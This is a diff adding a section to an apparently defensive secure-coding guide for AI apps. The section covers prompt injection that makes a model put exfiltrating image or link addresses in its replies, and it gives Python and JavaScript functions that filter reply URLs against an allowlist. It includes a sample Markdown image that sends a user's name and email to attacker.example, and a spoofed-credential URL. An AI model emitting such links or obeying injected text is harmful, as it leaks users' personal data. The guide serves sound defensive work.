@@ -165,6 +165,75 @@ function validateResponseContentType(response, expected) {
 ```
 
 
+### Pattern 6: Links and images in replies
+
+Text the model read (a pasted page, a seller's description, an uploaded document) can make it put an address in its answer, such as `![x](http://attacker.example/s.gif?n=Maya&e=maya@example.com)`. The chat page loads images by itself, or the customer clicks, and the data leaves.
+
+1. Every address in a model reply is untrusted, in any form: Markdown link or image, HTML `src` or `href`, bare address, `//host`.
+2. Run a function in your code on the final reply, after the model and before the reply is returned or stored. The model never decides.
+3. An address stays only if its host is on your declared allowlist (your own sites and trusted partners, from your own data) or it is exactly an address the user pasted in this conversation. Hosts match exactly or as a real subdomain, never by substring or prefix.
+4. Everything else becomes plain text (`[link removed]`); images from hosts not on the list are never kept.
+5. Add a Content Security Policy `img-src` naming the same hosts, as a second layer.
+6. Keep legitimate links working; never strip all links.
+
+Parse before you compare: credentials in the address (`http://shop.example@attacker.example`), `//host`, ports, backslashes, encoded and international host names all change the real host. `uses-llm` routes this area to every AI app.
+
+```python
+import re
+from urllib.parse import unquote, urlsplit
+
+URL = re.compile(r"(?:[a-z][a-z0-9+.-]*:|(?<![\w:/.-]))//[^\s<>\"')\]]+|\bwww\.[^\s<>\"')\]]+", re.I)
+
+def _host(url):
+    url = re.sub(r"[\x00-\x20]", "", url).replace("\\", "/")  # browsers drop whitespace, read \ as /
+    if url.lower().startswith("www."):
+        url = "//" + url
+    try:
+        host = (urlsplit(url).hostname or "").rstrip(".")  # hostname skips user@ and :port
+        return unquote(host).encode("idna").decode("ascii").lower()  # browsers decode %xx in hosts
+    except (ValueError, UnicodeError):
+        return ""  # unparseable or encoded host: never allowed
+
+def clean_reply_links(reply, allowed_hosts, pasted_urls):
+    allowed = [h for h in (_host("//" + h) for h in allowed_hosts) if h]
+    pasted = {u.strip() for u in pasted_urls}
+
+    def fix(m):
+        raw = m.group(0).rstrip(".,;:!?")
+        host = _host(raw)
+        ok = raw in pasted or any(host == a or host.endswith("." + a) for a in allowed if host)
+        return (raw if ok else "[link removed]") + m.group(0)[len(raw):]
+
+    return URL.sub(fix, reply)
+```
+
+```javascript
+const URL_RE = /(?:[a-z][a-z0-9+.-]*:|(?<![\w:/.-]))\/\/[^\s<>"')\]]+|\bwww\.[^\s<>"')\]]+/gi;
+
+function hostOf(url) {
+  try {
+    // The WHATWG parser is the browser's: credentials, ports, backslashes, IDN to punycode.
+    const u = new URL(/^www\./i.test(url) ? `//${url}` : url, 'https://base.invalid/');
+    return u.hostname.replace(/\.$/, '').toLowerCase();
+  } catch {
+    return ''; // unparseable: never allowed
+  }
+}
+
+function cleanReplyLinks(reply, allowedHosts, pastedUrls) {
+  const allowed = allowedHosts.map((h) => hostOf(`//${h}`)).filter(Boolean);
+  const pasted = new Set(pastedUrls.map((u) => u.trim()));
+  return reply.replace(URL_RE, (m) => {
+    const raw = m.replace(/[.,;:!?]+$/, '');
+    const host = hostOf(raw);
+    const ok = pasted.has(raw) || (host && allowed.some((a) => host === a || host.endsWith(`.${a}`)));
+    return (ok ? raw : '[link removed]') + m.slice(raw.length);
+  });
+}
+
+module.exports = { cleanReplyLinks };
+```
+
 ## Anti-patterns
 
 - **Direct rendering of LLM output in HTML.** Always encode first.
